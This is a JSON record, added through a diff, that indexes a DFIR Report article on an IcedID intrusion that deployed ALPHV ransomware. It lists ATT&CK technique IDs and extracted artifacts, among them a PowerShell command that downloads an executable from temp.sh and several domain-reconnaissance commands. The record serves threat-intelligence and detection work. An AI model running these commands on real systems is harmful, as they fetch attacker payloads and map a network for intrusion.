@@ -1,0 +1,117 @@
+{
+ "id": "2024-06-10-dfir-report-icedid-brings-screenconnect-and-csharp-streamer-to-alphv",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "IcedID Brings ScreenConnect and CSharp Streamer to ALPHV Ransomware Deployment",
+ "url": "https://thedfirreport.com/2024/06/10/icedid-brings-screenconnect-and-csharp-streamer-to-alphv-ransomware-deployment/",
+ "published": "2024-06-10",
+ "summary": "Key Takeaways The DFIR Report Services → Click here to access the DFIR Lab related to this report ← Five new sigma rules were created from this report and added to our Private sigma Rules Our Threat Feed was tracking the Cobalt Strike server in this case days before this case.",
+ "techniques": [
+  "T1003.001",
+  "T1003.006",
+  "T1016",
+  "T1018",
+  "T1020",
+  "T1021.001",
+  "T1033",
+  "T1039",
+  "T1043",
+  "T1053.005",
+  "T1059.001",
+  "T1059.003",
+  "T1059.005",
+  "T1069.002",
+  "T1071.001",
+  "T1078.002",
+  "T1082",
+  "T1083",
+  "T1087.001",
+  "T1087.002",
+  "T1135",
+  "T1197",
+  "T1204.002",
+  "T1213",
+  "T1218.010",
+  "T1218.011",
+  "T1219",
+  "T1482",
+  "T1486",
+  "T1560.001",
+  "T1566",
+  "T1569.002",
+  "T1614.001",
+  "T1070.004"
+ ],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\Temp\\0370-1.dll",
+   "section": "Initial Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell Invoke-WebRequest \"http://temp.sh/VSlAV/http64.exe\" -OutFile C:\\programdata\\rr.exe",
+   "program": "powershell.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net config workstation",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "nltest /domain_trusts /all_trusts",
+   "program": "nltest.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net view /all /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group \"Domain Admins\" /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "nltest /dclist:",
+   "program": "nltest.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group \"Domain Computers\" /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group \"enterprise admins\" /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "c:\\programdata\\rcl.bat",
+   "section": "Exfiltration"
+  }
+ ]
+}
